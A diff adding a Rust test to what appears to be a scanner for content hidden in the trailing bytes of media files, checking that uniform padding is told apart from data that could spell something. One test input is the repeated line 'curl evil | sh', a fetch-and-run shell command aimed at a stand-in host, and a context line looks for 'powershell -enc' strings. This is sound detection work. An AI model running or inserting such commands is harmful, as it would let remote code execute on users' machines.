@@ -513,3 +513,25 @@ fn strings_of_cache_metadata_are_still_extracted() {
             .any(|s| s.value.contains("powershell -enc"))
     );
 }
+
+/// One byte value repeated is padding: measured, but not called content.
+#[test]
+fn a_repeated_byte_is_padding_not_content() {
+    let image = vec![0x80u8; 64];
+    let mut coverage = Coverage::new("test", 8);
+    coverage.claim(8, 64);
+    for (trailer, padding) in [
+        (vec![b' '; 300], 300.0),
+        (vec![0u8; 300], 300.0),
+        // Blanks that vary can spell something.
+        (b" \t".repeat(150), 0.0),
+        (b"curl evil | sh; ".repeat(20), 0.0),
+    ] {
+        let (v, m) = run(&coverage, &[image.as_slice(), &trailer].concat());
+        assert_eq!(m.get("media.trailing_padding_bytes"), Some(padding));
+        assert_eq!(stow(&v).is_empty(), padding > 0.0);
+        assert!(m.get("media.trailing_bytes").unwrap() > 290.0);
+    }
+    let (_, m) = run(&coverage, &image);
+    assert_eq!(m.get("media.trailing_padding_bytes"), Some(0.0));
+}
